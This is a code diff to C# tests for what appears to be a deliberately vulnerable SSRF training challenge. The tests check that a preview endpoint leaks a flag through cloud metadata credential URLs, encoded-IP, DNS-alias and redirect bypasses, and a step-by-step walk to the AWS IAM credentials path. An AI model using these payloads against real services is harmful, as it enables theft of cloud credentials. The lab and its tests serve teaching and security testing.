@@ -9,6 +9,7 @@ public class SsrfMissionTests(WebApplicationFactory<Program> factory) : MissionT
 {
     [Theory]
     [InlineData("http://169.254.169.254/latest/credentials")]
+    [InlineData("http://169.254.169.254/latest/meta-data/iam/security-credentials/core-role")]    // the real AWS path
     [InlineData("http://2852039166/latest/credentials")]                                         // decimal IP
     [InlineData("http://metadata.internal/latest/credentials")]                                  // DNS alias
     [InlineData("https://redirect.example/?to=http://169.254.169.254/latest/credentials")]       // redirect
@@ -18,6 +19,14 @@ public class SsrfMissionTests(WebApplicationFactory<Program> factory) : MissionT
 
         Assert.Contains(Flag, preview.GetProperty("snippet").GetString());
     }
+
+    [Theory]
+    [InlineData("http://169.254.169.254/latest/", "meta-data/")]
+    [InlineData("http://169.254.169.254/latest/meta-data/", "iam/")]
+    [InlineData("http://169.254.169.254/latest/meta-data/iam/", "security-credentials/")]
+    [InlineData("http://169.254.169.254/latest/meta-data/iam/security-credentials/", "core-role")]
+    public async Task Each_metadata_level_lists_the_next_one(string url, string next) =>
+        Assert.Contains(next, (await Preview(url)).GetProperty("snippet").GetString());
 
     [Fact]
     public async Task Normal_preview_returns_the_title()
